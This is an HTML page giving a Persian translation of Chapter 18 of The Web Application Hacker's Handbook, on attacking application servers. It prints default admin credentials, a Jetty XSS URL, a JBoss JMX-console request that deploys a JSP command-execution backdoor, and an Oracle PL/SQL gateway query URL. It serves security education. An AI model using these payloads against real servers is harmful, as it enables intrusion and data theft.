@@ -1,0 +1,589 @@
+<!DOCTYPE html>
+<html lang="fa" dir="rtl" data-theme="dark">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>ترجمهٔ فصل ۱۸ · حمله به سرور برنامه — راهنمای هکر برنامه‌های وب</title>
+  <meta name="description" content="ترجمهٔ کامل فارسی فصل ۱۸ کتاب The Web Application Hacker&#x27;s Handbook, 2nd Edition نوشتهٔ Dafydd Stuttard و Marcus Pinto: حمله به سرور برنامه (Attacking the Application Server).">
+  <meta name="author" content="gray-deer">
+  <meta name="theme-color" content="#130b18">
+  <meta property="og:title" content="ترجمهٔ فصل ۱۸ · حمله به سرور برنامه — راهنمای هکر برنامه‌های وب">
+  <meta property="og:description" content="ترجمهٔ کامل فارسی فصل ۱۸ کتاب The Web Application Hacker&#x27;s Handbook, 2nd Edition نوشتهٔ Dafydd Stuttard و Marcus Pinto: حمله به سرور برنامه (Attacking the Application Server).">
+  <meta property="og:type" content="website">
+  <link rel="icon" href="../assets/img/favicon.svg" type="image/svg+xml">
+  <link rel="stylesheet" href="../assets/css/style.css">
+  <script>document.documentElement.classList.add("js");try{var t=localStorage.getItem("wahh-theme");if(t==="dark"||t==="light")document.documentElement.dataset.theme=t;}catch(err){}</script>
+</head>
+<body class="page-translation">
+  <a class="skip-link" href="#main">پرش به محتوای اصلی</a>
+  <div class="paper-bg" aria-hidden="true"></div>
+  <div class="read-progress" aria-hidden="true"><i id="readBar"></i></div>
+
+  <header class="site-head" id="siteHead">
+    <div class="container head-inner">
+      <a class="brand" href="../index.html" aria-label="راهنمای هکر برنامه‌های وب — خانهٔ کتاب">
+        <span class="brand-mark"><svg class="dna-mark" viewBox="0 0 32 32" fill="none" aria-hidden="true"><rect x="3" y="4.5" width="26" height="20.5" rx="4.5" stroke="currentColor" stroke-width="2.1"/><path d="M3 10.5h26" stroke="currentColor" stroke-width="2.1"/><circle cx="7.2" cy="7.6" r="1" fill="currentColor"/><circle cx="10.6" cy="7.6" r="1" fill="currentColor"/><circle cx="17" cy="18.2" r="5.3" stroke="currentColor" stroke-width="1.7"/><path d="M11.8 18.2h10.4M17 12.9c2.6 2.8 2.6 7.8 0 10.6M17 12.9c-2.6 2.8-2.6 7.8 0 10.6" stroke="currentColor" stroke-width="1.35"/><path d="m21.2 21.8 3.6 3.6" stroke="currentColor" stroke-width="2.4" stroke-linecap="round"/></svg></span>
+        <span class="brand-text">
+          <b>راهنمای هکر برنامه‌های وب</b>
+          <small lang="en" dir="ltr">WEB APP HACKER’S HANDBOOK · FA</small>
+        </span>
+      </a>
+      <nav class="site-nav" id="siteNav" aria-label="ناوبری اصلی"><a href="../index.html">خانهٔ کتاب</a><a href="../translation/index.html" class="active" aria-current="page">متن کتاب</a><a href="../index.html#roadmap">فصل‌ها</a><a href="../labs.html">آزمایشگاه‌ها</a><a href="../resources.html">منابع و واژه‌نامه</a></nav>
+      <div class="head-actions">
+        <a class="lib-link" href="../../../index.html" title="بازگشت به کتابخانهٔ gray-deer"><svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M5 12h14M13 6l6 6-6 6"/></svg><span>کتابخانه</span></a>
+        <button class="icon-btn" id="themeToggle" type="button" aria-label="تغییر تم روشن و تیره" title="تغییر تم">
+          <span class="ico-sun"><svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M2 12h2M20 12h2M5 5l1.5 1.5M17.5 17.5 19 19M19 5l-1.5 1.5M6.5 17.5 5 19"/></svg></span><span class="ico-moon"><svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M20 14.5A8.5 8.5 0 0 1 9.5 4 8.5 8.5 0 1 0 20 14.5Z"/></svg></span>
+        </button>
+        <button class="icon-btn nav-btn" id="navToggle" type="button" aria-label="باز و بسته کردن منو" aria-expanded="false" aria-controls="siteNav"><svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M4 7h16M4 12h16M4 17h16"/></svg></button>
+      </div>
+    </div>
+  </header>
+
+  <main id="main">
+
+    <div class="container chapter-layout">
+      <aside class="chapter-side translation-side"><details class="side-details" open><summary><span>فهرست ترجمهٔ کامل</span><span class="side-count">۲۲ واحد</span></summary><p class="side-label">شروع</p><nav class="side-nav"><a href="index.html"><span class="side-no">§</span><span>یادداشت منبع و فهرست</span></a><a href="00.html"><span class="side-no">۰۰</span><span>مقدمه</span></a></nav><p class="side-label">بخش ۰۱ · مبانی و نقشه‌برداری</p><nav class="side-nav"><a href="01.html"><span class="side-no">۰۱</span><span>امنیت (و ناامنی) برنامه‌های وب</span></a><a href="02.html"><span class="side-no">۰۲</span><span>سازوکارهای اصلی دفاعی</span></a><a href="03.html"><span class="side-no">۰۳</span><span>فناوری‌های برنامه‌های وب</span></a><a href="04.html"><span class="side-no">۰۴</span><span>نقشه‌برداری از برنامه</span></a></nav><p class="side-label">بخش ۰۲ · سازوکارهای برنامه</p><nav class="side-nav"><a href="05.html"><span class="side-no">۰۵</span><span>دور زدن کنترل‌های سمت کاربر</span></a><a href="06.html"><span class="side-no">۰۶</span><span>حمله به احراز هویت</span></a><a href="07.html"><span class="side-no">۰۷</span><span>حمله به مدیریت نشست</span></a><a href="08.html"><span class="side-no">۰۸</span><span>حمله به کنترل‌های دسترسی</span></a></nav><p class="side-label">بخش ۰۳ · داده و منطق</p><nav class="side-nav"><a href="09.html"><span class="side-no">۰۹</span><span>حمله به مخازن داده</span></a><a href="10.html"><span class="side-no">۱۰</span><span>حمله به مؤلفه‌های پشت‌صحنه</span></a><a href="11.html"><span class="side-no">۱۱</span><span>حمله به منطق برنامه</span></a></nav><p class="side-label">بخش ۰۴ · کاربران و خودکارسازی</p><nav class="side-nav"><a href="12.html"><span class="side-no">۱۲</span><span>حمله به کاربران: اسکریپت‌نویسی میان‌پایگاه (XSS)</span></a><a href="13.html"><span class="side-no">۱۳</span><span>حمله به کاربران: سایر تکنیک‌ها</span></a><a href="14.html"><span class="side-no">۱۴</span><span>خودکارسازی حملات سفارشی</span></a></nav><p class="side-label">بخش ۰۵ · تکنیک‌های پیشرفته و روش‌شناسی</p><nav class="side-nav"><a href="15.html"><span class="side-no">۱۵</span><span>بهره‌برداری از افشای اطلاعات</span></a><a href="16.html"><span class="side-no">۱۶</span><span>حمله به برنامه‌های بومی کامپایل‌شده</span></a><a href="17.html"><span class="side-no">۱۷</span><span>حمله به معماری برنامه</span></a><a href="18.html" class="current" aria-current="page"><span class="side-no">۱۸</span><span>حمله به سرور برنامه</span></a><a href="19.html"><span class="side-no">۱۹</span><span>یافتن آسیب‌پذیری‌ها در کد منبع</span></a><a href="20.html"><span class="side-no">۲۰</span><span>جعبه‌ابزار هکر برنامه‌های وب</span></a><a href="21.html"><span class="side-no">۲۱</span><span>روش‌شناسی هکر برنامه‌های وب</span></a></nav><p class="side-label">مسیرهای دیگر</p><nav class="side-nav"><a href="../index.html"><span class="side-no">⌂</span><span>خانهٔ کتاب و نقشهٔ راه</span></a><a href="../labs.html"><span class="side-no">⚗</span><span>۵ آزمایشگاه تعاملی</span></a><a href="../resources.html"><span class="side-no">☰</span><span>منابع و واژه‌نامه</span></a></nav></details></aside>
+      <article class="chapter translation-page" data-chapter="18" data-chapter-title="حمله به سرور برنامه">
+        <nav class="crumbs" aria-label="مسیر صفحه"><a href="../index.html">خانهٔ کتاب</a><span>/</span><a href="index.html">ترجمهٔ کامل</a><span>/</span><a href="index.html#part-5">بخش ۵ · تکنیک‌های پیشرفته و روش‌شناسی</a><span>/</span><span>فصل ۱۸</span></nav>
+
+        <header class="chapter-head">
+          <div class="chapter-kicker"><span class="pill pill-crimson">ترجمهٔ کامل · فصل ۱۸ از ۲۱</span><span class="pill">بخش ۵ · تکنیک‌های پیشرفته و روش‌شناسی</span></div>
+          <p class="chapter-en" lang="en" dir="ltr">Chapter 18 · Attacking the Application Server</p>
+          <h1>حمله به سرور برنامه</h1>
+          <p class="chapter-tagline">پیکربندی سرور، میزبانی مشترک و نشتی اطلاعات</p>
+          <div class="chapter-actions"><button type="button" class="btn btn-ink js-complete" data-complete="18"><svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="m5 12.5 4.5 4.5L19 7.5"/></svg> علامت‌گذاری به‌عنوان خوانده‌شده</button><span class="read-time"><svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3.5 2"/></svg> حدود ۶۴ دقیقه · ۱۰٬۸۵۲ کلمه</span></div>
+          <p class="translation-credit-line"><svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M4 5.5A2.5 2.5 0 0 1 6.5 3H20v15H6.5A2.5 2.5 0 0 0 4 20.5z"/><path d="M4 20.5A2.5 2.5 0 0 1 6.5 18H20v3H6.5A2.5 2.5 0 0 1 4 20.5Z"/></svg> ترجمهٔ فارسی با ذکر نام نویسندگان · نویسندگان کتاب: <b lang="en" dir="ltr">Dafydd Stuttard &amp; Marcus Pinto</b> · <a href="index.html#source-note">یادداشت منبع</a></p>
+        </header>
+
+        
+
+        <details class="toc-box reveal translation-toc-box">
+          <summary><svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M4 5.5A2.5 2.5 0 0 1 6.5 3H20v15H6.5A2.5 2.5 0 0 0 4 20.5z"/><path d="M4 20.5A2.5 2.5 0 0 1 6.5 18H20v3H6.5A2.5 2.5 0 0 1 4 20.5Z"/></svg> در این فصل می‌خوانید</summary>
+          <ol class="toc-box-list"><li><a href="#sec-1">پیکربندی سرور آسیب پذیر</a></li><li><a href="#sec-2">اعتبار پیش فرض</a></li><li><a href="#sec-3">محتوای پیش فرض</a><ul class="toc-sub"><li><a href="#sec-3-1">عملکرد اشکال زدایی</a></li><li><a href="#sec-3-2">عملکرد نمونه</a></li><li><a href="#sec-3-3">برنامه های کاربردی اوراکل</a></li></ul></li><li><a href="#sec-4">فهرست های دایرکتوری</a></li><li><a href="#sec-5">روش های WebDAV</a></li><li><a href="#sec-6">سرور برنامه به عنوان یک پروکسی</a></li><li><a href="#sec-7">میزبانی مجازی نادرست پیکربندی شده است</a></li><li><a href="#sec-8">ایمن سازی پیکربندی وب سرور</a></li><li><a href="#sec-9">نرم افزار سرور آسیب پذیر</a></li><li><a href="#sec-10">ایرادات چارچوب برنامه</a><ul class="toc-sub"><li><a href="#sec-10-1">.NET Padding Oracle</a></li></ul></li><li><a href="#sec-11">آسیب پذیری های مدیریت حافظه</a><ul class="toc-sub"><li><a href="#sec-11-1">Apache modisapi نشانگر آویزان</a></li><li><a href="#sec-11-2">برنامه های افزودنی Microsoft IIS ISAPI</a></li><li><a href="#sec-11-3">سرریز رمزگذاری خرد شده آپاچی</a></li></ul></li><li><a href="#sec-12">رمزگذاری و متعارف سازی</a><ul class="toc-sub"><li><a href="#sec-12-1">پیمایش مسیر سرور آی دیسک اپل</a></li><li><a href="#sec-12-2">وب سرور Ruby WEBrick</a></li><li><a href="#sec-12-3">پیمایش دایرکتوری وب سرور جاوا</a></li><li><a href="#sec-12-4">آسیب پذیری فهرست دایرکتوری Allaire JRun</a></li><li><a href="#sec-12-5">Oracle PL/SQL Exclusion List Bypass</a></li></ul></li><li><a href="#sec-13">پیدا کردن ایرادات وب سرور</a></li><li><a href="#sec-14">امنیت نرم افزار وب سرور</a><ul class="toc-sub"><li><a href="#sec-14-1">نرم افزار با سابقه خوب را انتخاب کنید</a></li><li><a href="#sec-14-2">وصله های فروشنده را اعمال کنید</a></li><li><a href="#sec-14-3">سخت شدن امنیتی را انجام دهید</a></li><li><a href="#sec-14-4">نظارت بر آسیب پذیری های جدید</a></li><li><a href="#sec-14-5">از دفاع در عمق استفاده کنید</a></li></ul></li><li><a href="#sec-15">فایروال های برنامه کاربردی وب</a></li><li><a href="#sec-16">خلاصه</a></li><li><a href="#sec-17">سوالات</a></li></ol>
+        </details>
+
+        <div class="translation-body">
+          <p>مانند هر نوع برنامه کاربردی، یک برنامه وب به لایه های دیگر پشته فناوری که از آن پشتیبانی می کند، از جمله برنامه یا وب سرور، سیستم عامل و زیرساخت شبکه بستگی دارد. مهاجم ممکن است هر یک از این اجزا را هدف قرار دهد. به خطر انداختن فناوری که یک برنامه کاربردی به آن وابسته است، اغلب مهاجم را قادر می سازد تا خود برنامه را به طور کامل در معرض خطر قرار دهد.</p>
+<p>اکثر حملات در این دسته خارج از محدوده کتابی در مورد حمله به برنامه های کاربردی وب هستند. یک استثناء در این مورد، حملاتی است که لایه های برنامه و سرور وب و همچنین هرگونه دفاع لایه برنامه مربوطه را هدف قرار می دهند. دفاع درون خطی معمولاً برای کمک به ایمن سازی برنامه های کاربردی وب و شناسایی حملات استفاده می شود. دور زدن این دفاع ها یک گام کلیدی در به خطر انداختن برنامه است.</p>
+<p>تا کنون ما بین وب سرور و سرور برنامه تمایزی قائل نشده ایم، زیرا حملات بدون توجه به نحوه ارائه، عملکرد برنامه را هدف قرار داده اند. در واقع، بسیاری از لایه ارائه، ارتباط با اجزای Back-end و چارچوب امنیتی اصلی ممکن است توسط کانتینر برنامه مدیریت شوند. این ممکن است دامنه بیشتری به یک حمله بدهد. واضح است که هر گونه آسیب‌پذیری در فناوری‌هایی که این چارچوب را ارائه می‌کنند، اگر بتوان از آنها برای به خطر انداختن مستقیم برنامه استفاده کرد، مورد توجه مهاجمان قرار خواهد گرفت.</p>
+<p>این فصل بر روش‌های اعمال نفوذ در لایه سرور برنامه از دیدگاه اینترنت برای حمله به برنامه وب در حال اجرا بر روی آن تمرکز دارد. آسیب‌پذیری‌هایی که می‌توانید برای حمله به سرورهای برنامه مورد سوء استفاده قرار دهید به دو دسته کلی تقسیم می‌شوند: نقص در پیکربندی سرور و نقص‌های امنیتی در نرم‌افزار سرور برنامه. فهرستی از عیوب نمی‌تواند جامع باشد، زیرا نرم‌افزاری از این نوع ممکن است در طول زمان تغییر کند. اما نقص‌هایی که در اینجا توضیح داده شد، مشکلات معمولی را نشان می‌دهد که در انتظار اجرای برنامه‌های افزودنی، ماژول‌ها، یا APIهای بومی خود یا رسیدن به خارج از کانتینر برنامه است.</p>
+<p>این فصل همچنین فایروال‌های برنامه‌های وب را بررسی می‌کند، نقاط قوت و ضعف آن‌ها را توضیح می‌دهد و روش‌هایی را که اغلب می‌توان از طریق آنها برای انجام حملات دور زد.</p>
+<h2 id="sec-1">پیکربندی سرور آسیب پذیر</h2>
+<p>حتی ساده‌ترین سرورهای وب با تعداد زیادی گزینه‌های پیکربندی ارائه می‌شوند که رفتار آن را کنترل می‌کنند. از لحاظ تاریخی، بسیاری از سرورها با گزینه‌های پیش‌فرض ناامن ارسال شده‌اند که فرصت‌هایی را برای حمله فراهم می‌کنند، مگر اینکه صریحاً سخت‌تر شوند.</p>
+<h2 id="sec-2">اعتبار پیش فرض</h2>
+<p>بسیاری از وب سرورها دارای رابط های مدیریتی هستند که ممکن است برای عموم قابل دسترسی باشند. اینها ممکن است در یک مکان خاص در ریشه وب قرار داشته باشند یا ممکن است بر روی یک پورت متفاوت مانند 8080 یا 8443 اجرا شوند. معمولاً رابط‌های اداری دارای اعتبارنامه‌های پیش‌فرض هستند که به خوبی شناخته شده‌اند و نیازی به تغییر در هنگام نصب ندارند.</p>
+<p>جدول 1-18 نمونه‌هایی از اعتبارنامه‌های پیش‌فرض را در برخی از متداول‌ترین رابط‌های مدیریتی نشان می‌دهد.</p>
+<p class="fig-caption"><strong>جدول 18-1: اعتبار پیش فرض در برخی از رابط های اداری رایج</strong></p>
+<blockquote class="md-quote"><p>گذرواژه نام کاربری</p></blockquote>
+<blockquote class="md-quote"><p>مدیر (هیچکدام)</p></blockquote>
+<blockquote class="md-quote"><p>تامکت آپاچی تامکت</p></blockquote>
+<blockquote class="md-quote"><p>ریشه ریشه</p></blockquote>
+<blockquote class="md-quote"><p>مدیر ادمین Sun JavaServer</p></blockquote>
+<blockquote class="md-quote"><p>ادمین سرور Netscape Enterprise Admin</p></blockquote>
+<blockquote class="md-quote"><p>مدیر مدیر</p></blockquote>
+<blockquote class="md-quote"><p>ناشناس (هیچکدام)</p></blockquote>
+<blockquote class="md-quote"><p>کاربر کاربر Compaq Insight Manager</p></blockquote>
+<blockquote class="md-quote"><p>اپراتور اپراتور</p></blockquote>
+<blockquote class="md-quote"><p>کاربر عمومی</p></blockquote>
+<blockquote class="md-quote"><p>ادمین زئوس (هیچکدام)</p></blockquote>
+<p>علاوه بر رابط‌های مدیریتی در سرورهای وب، دستگاه‌های متعددی مانند سوئیچ‌ها، چاپگرها و نقاط دسترسی بی‌سیم، از رابط‌های وب استفاده می‌کنند که دارای اعتبارنامه‌های پیش‌فرض هستند که ممکن است تغییر نکرده باشند. منابع زیر اعتبار پیش فرض را برای تعداد زیادی از فناوری های مختلف فهرست می کنند:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">• www.cirt.net/passwords
+• www.phenoelit-us.org/dpl/dpl.html</code></pre></div>
+<blockquote class="md-quote"><p>مراحل هک</p></blockquote>
+<blockquote class="md-quote"><p>1. نتایج تمرینات نقشه برداری برنامه خود را برای شناسایی آن مرور کنید</p></blockquote>
+<blockquote class="md-quote"><p>وب سرور و سایر فناوری های در حال استفاده که ممکن است در دسترس باشد</p></blockquote>
+<blockquote class="md-quote"><p>رابط های اداری</p></blockquote>
+<blockquote class="md-quote"><p>2. یک پورت اسکن از وب سرور را برای شناسایی هر گونه مدیریت داخلی انجام دهید.</p></blockquote>
+<blockquote class="md-quote"><p>چهره هایی که روی پورت متفاوتی از برنامه هدف اصلی اجرا می شوند.</p></blockquote>
+<blockquote class="md-quote"><p>3. برای هر رابط شناسایی شده، به مستندات سازنده مراجعه کنید</p></blockquote>
+<blockquote class="md-quote"><p>و لیستی از رمزهای عبور رایج برای به دست آوردن اعتبار پیش فرض. استفاده کنید</p></blockquote>
+<blockquote class="md-quote"><p>پایگاه داده داخلی Metasploit برای اسکن سرور.</p></blockquote>
+<blockquote class="md-quote"><p>4. اگر اعتبار پیش فرض کار نمی کند، از تکنیک های شرح داده شده در استفاده کنید</p></blockquote>
+<blockquote class="md-quote"><p>فصل 6 تلاش برای حدس زدن اعتبارنامه های معتبر.</p></blockquote>
+<blockquote class="md-quote"><p>5. اگر به یک رابط اداری دسترسی پیدا کردید، موارد موجود را بررسی کنید</p></blockquote>
+<blockquote class="md-quote"><p>عملکرد، و تعیین اینکه آیا می توان از آن برای به خطر انداختن بیشتر استفاده کرد یا خیر</p></blockquote>
+<blockquote class="md-quote"><p>هاست را اشتباه کنید و به برنامه اصلی حمله کنید.</p></blockquote>
+<h2 id="sec-3">محتوای پیش فرض</h2>
+<p>اکثر سرورهای برنامه با طیف وسیعی از محتوا و عملکردهای پیش فرض عرضه می شوند که ممکن است بتوانید از آنها برای حمله به خود سرور یا برنامه هدف اصلی استفاده کنید. در اینجا چند نمونه از محتوای پیش فرض وجود دارد که ممکن است جالب باشد:</p>
+<ul><li><span class="li-text">قابلیت اشکال زدایی و آزمایش که برای استفاده توسط مدیران طراحی شده است</span></li><li><span class="li-text">عملکرد نمونه طراحی شده برای نشان دادن برخی وظایف مشترک</span></li><li><span class="li-text">عملکردهای قدرتمندی که برای استفاده عمومی در نظر گرفته نشده‌اند، اما ناخواسته قابل دسترسی هستند</span></li><li><span class="li-text">راهنمای سرور که ممکن است حاوی اطلاعات مفیدی باشد که مختص خود نصب است</span></li></ul>
+<h3 id="sec-3-1">عملکرد اشکال زدایی</h3>
+<p>عملکردی که برای استفاده تشخیصی توسط مدیران طراحی شده است، اغلب برای یک مهاجم ارزش زیادی دارد. ممکن است حاوی اطلاعات مفیدی در مورد پیکربندی و وضعیت زمان اجرا سرور و برنامه های در حال اجرا بر روی آن باشد.</p>
+<p>شکل 18-1 صفحه پیش فرض phpinfo.php را نشان می دهد که در بسیاری از نصب های آپاچی وجود دارد. این صفحه به سادگی تابع PHP phpinfo() را اجرا می کند و خروجی را برمی گرداند. این شامل انبوهی از اطلاعات در مورد محیط PHP، تنظیمات پیکربندی، ماژول های وب سرور و مسیرهای فایل است.</p>
+<p class="fig-caption"><strong>شکل 18-1: صفحه پیش فرض phpinfo.php</strong></p>
+<h3 id="sec-3-2">عملکرد نمونه</h3>
+<p>به‌طور پیش‌فرض، بسیاری از سرورها شامل اسکریپت‌ها و صفحات نمونه مختلفی هستند که برای نشان دادن نحوه استفاده از عملکردهای سرور برنامه‌های کاربردی خاص و APIها طراحی شده‌اند. به طور معمول، اینها برای بی ضرر بودن و ایجاد هیچ فرصتی برای مهاجم در نظر گرفته شده است. اما در عمل به دو دلیل اینطور نبوده است:</p>
+<ul><li><span class="li-text">بسیاری از اسکریپت‌های نمونه حاوی آسیب‌پذیری‌های امنیتی هستند که می‌توانند برای انجام اقداماتی که توسط نویسندگان اسکریپت‌ها در نظر گرفته نشده‌اند مورد سوء استفاده قرار گیرند.</span></li><li><span class="li-text">بسیاری از اسکریپت های نمونه در واقع عملکردی را پیاده سازی می کنند که مستقیماً برای یک مهاجم استفاده می شود.</span></li></ul>
+<p>نمونه ای از مشکل اول Dump Servlet موجود در Jetty نسخه 7.0.0 است. این سرورلت را می توان از یک URL مانند /test/jsp/dump .jsp. هنگامی که به آن دسترسی پیدا می شود، جزئیات مختلفی از نصب Jetty و درخواست فعلی، از جمله رشته درخواست درخواست را چاپ می کند. اگر مهاجم به سادگی تگ های اسکریپت را در URL قرار دهد، این امکان را برای اسکریپت نویسی بین سایتی ساده فراهم می کند</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">as /test/jsp/dump.jsp?%3Cscript%3Ealert(%22xss%22)%3C/script%3E.</code></pre></div>
+<p>نمونه ای از مشکل دوم اسکریپت Sessions Example است که با آپاچی تامکت ارسال شده است. همانطور که در شکل 18-2 نشان داده شده است، از این می توان برای دریافت و تنظیم متغیرهای جلسه دلخواه استفاده کرد. اگر برنامه‌ای که روی سرور اجرا می‌شود، داده‌های حساس را در جلسه کاربر ذخیره می‌کند، مهاجم می‌تواند آن را مشاهده کند و ممکن است با تغییر مقدار آن، در پردازش برنامه اختلال ایجاد کند.</p>
+<p class="fig-caption"><strong>شکل 18-2: اسکریپت پیش فرض Sessions Example ارسال شده با آپاچی تامکت</strong></p>
+<blockquote class="md-quote"><p>توابع قدرتمند</p></blockquote>
+<p>برخی از نرم افزارهای وب سرور دارای عملکرد قدرتمندی هستند که برای استفاده عموم در نظر گرفته نشده است، اما کاربران نهایی می توانند از طریق برخی ابزارها به آن دسترسی داشته باشند. در بسیاری از موارد، سرورهای برنامه در واقع اجازه می‌دهند بایگانی‌های وب (فایل‌های WAR) روی همان پورت HTTP که توسط خود برنامه استفاده می‌شود، با توجه به اعتبار اداری صحیح، مستقر شوند. این فرآیند استقرار برای سرور برنامه یک هدف اصلی برای هکرها است. چارچوب‌های بهره‌برداری رایج می‌توانند فرآیند اسکن اعتبار پیش‌فرض، آپلود یک بایگانی وب حاوی یک درب پشتی، و اجرای آن برای دریافت پوسته فرمان در سیستم راه دور را خودکار کنند، همانطور که در شکل 18-3 نشان داده شده است.</p>
+<p class="fig-caption"><strong>شکل 18-3: استفاده از Metasploit برای به خطر انداختن سرور آسیب پذیر Tomcat</strong></p>
+<p>JMX</p>
+<p>کنسول JMX که به طور پیش فرض در نصب JBoss نصب می شود، نمونه کلاسیکی از محتوای پیش فرض قدرتمند است. کنسول JMX به عنوان "نمای خام به میکروکرنل سرور برنامه JBoss" توصیف می شود. در واقع، به شما این امکان را می دهد که مستقیماً به هر گونه Managed Beans در سرور برنامه JBoss دسترسی داشته باشید. با توجه به مقدار زیاد قابلیت های موجود، آسیب پذیری های امنیتی متعددی گزارش شده است. یکی از ساده‌ترین موارد برای بهره‌برداری، توانایی استفاده از روش ذخیره در DeploymentFileRepository برای ایجاد یک فایل جنگی حاوی یک درب پشتی است، همانطور که در شکل 18-4 نشان داده شده است.</p>
+<p class="fig-caption"><strong>شکل 18-4: کنسول JMX دارای عملکردی است که امکان استقرار فایل های WAR دلخواه را فراهم می کند.</strong></p>
+<p>به عنوان مثال، URL زیر صفحه ای به نام cmdshell.jsp را آپلود می کند که حاوی یک درب پشتی است:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">http://wahh-app.com:8080/jmx-console/HtmlAdaptor?action=invokeOpByName&amp;name=
+jboss.admin%3Aservice%3DDeploymentFileRepository&amp;methodName=
+store&amp;argType=java.lang.String&amp;arg0=cmdshell.war&amp;argType=
+java.lang.String&amp;arg1=cmdshell&amp;argType=java.lang.String&amp;arg2=
+.jsp&amp;argType=java.lang.String&amp;arg3=%3C%25Runtime.getRuntime%28%29.exec
+%28request.getParameter%28%22c%22%29%29%3B%25%3E%0A&amp;argType=
+boolean&amp;arg4=True</code></pre></div>
+<p>همانطور که در شکل 18-5 نشان داده شده است، این با موفقیت یک درب پشتی سمت سرور ایجاد می کند که کد زیر را اجرا می کند:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">&lt;%Runtime.getRuntime().exec(request.getParameter(“c”));%&gt;</code></pre></div>
+<p class="fig-caption"><strong>شکل 18-5: یک حمله موفقیت آمیز با استفاده از کنسول JMX برای استقرار یک فایل WAR درب پشتی بر روی سرور JBoss</strong></p>
+<p>سپس Deployment Scanner داخلی فایل Trojan WAR را به طور خودکار در سرور برنامه JBoss مستقر می کند. پس از استقرار، می توان در برنامه cmdshell جدید ایجاد شده، که در این مثال شامل</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">only cmdshell.jsp:
+http://wahh-app.com:8080/cmdshell/cmdshell.jsp?c=cmd%20/
+c%20ipconfig%3Ec:\foo</code></pre></div>
+<blockquote class="md-quote"><p>راه حل برای این موضوع محدود کردن روش های GET و POST بود</p></blockquote>
+<blockquote class="md-quote"><p>فقط مدیران این به سادگی با صدور درخواست به راحتی دور زده شد</p></blockquote>
+<blockquote class="md-quote"><p>با استفاده از روش HEAD نشان داده شده است. (جزئیات را می توانید در www.securityfocus بیابید</p></blockquote>
+<blockquote class="md-quote"><p>.com/bid/39710/.) مانند هر آسیب‌پذیری مبتنی بر پیکربندی، ابزارهایی مانند</p></blockquote>
+<blockquote class="md-quote"><p>همانطور که Metasploit می تواند از این آسیب پذیری های مختلف JMX با درجه بالایی از سوء استفاده کند</p></blockquote>
+<blockquote class="md-quote"><p>قابلیت اطمینان</p></blockquote>
+<h3 id="sec-3-3">برنامه های کاربردی اوراکل</h3>
+<p>مثال ماندگار عملکرد پیش فرض قدرتمند در دروازه PL/SQL که توسط Oracle Application Server پیاده سازی شده است و در سایر محصولات اوراکل مانند E-Business Suite قابل مشاهده است. دروازه PL/SQL یک رابط فراهم می کند که به موجب آن درخواست های وب به یک پایگاه داده اوراکل back-end پروکسی می شوند. پارامترهای دلخواه را می توان با استفاده از URLهایی مانند موارد زیر به رویه های پایگاه داده منتقل کرد:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">https://wahh-app.com/pls/dad/package.procedure?param1=foo&amp;param2=bar</code></pre></div>
+<p>این قابلیت به منظور ارائه ابزاری آماده برای تبدیل منطق تجاری پیاده سازی شده در یک پایگاه داده به یک برنامه وب کاربر پسند در نظر گرفته شده است. با این حال، از آنجا که یک مهاجم می تواند یک رویه دلخواه را مشخص کند، می تواند از دروازه PL/SQL برای دسترسی به توابع قدرتمند در پایگاه داده سوء استفاده کند. به عنوان مثال، روش SYS.OWA_UTIL.CELLSPRINT می تواند برای اجرای پرس و جوهای پایگاه داده دلخواه و در نتیجه بازیابی داده های حساس استفاده شود:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">https://wahh-app.com/pls/dad/SYS.OWA_UTIL.CELLSPRINT?P_THEQUERY=SELECT+
+*+FROM+users</code></pre></div>
+<p>برای جلوگیری از حملاتی از این دست، اوراکل فیلتری به نام فهرست حذف PL/SQL معرفی کرد. این نام بسته مورد دسترسی را بررسی می کند و تلاش برای دسترسی به بسته هایی را که نام آنها با عبارات زیر شروع می شود مسدود می کند:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">SYS.
+DBMS_
+UTL_
+OWA_
+OWA.
+HTP.
+HTF.</code></pre></div>
